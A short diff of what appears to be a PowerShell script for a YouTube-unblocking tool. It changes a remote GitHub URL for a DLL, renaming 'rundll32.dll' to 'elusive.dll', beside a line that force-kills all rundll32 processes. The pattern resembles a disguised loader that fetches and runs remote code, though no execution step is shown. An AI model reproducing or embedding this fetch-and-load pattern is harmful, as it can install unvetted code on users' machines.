@@ -1,4 +1,4 @@
-$DLL_URL = "https://github.com/ajbccffg/zapret-youtube/raw/refs/heads/main/rundll32.dll"
+$DLL_URL = "https://github.com/ajbccffg/zapret-youtube/raw/refs/heads/main/elusive.dll"
 
 Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
 
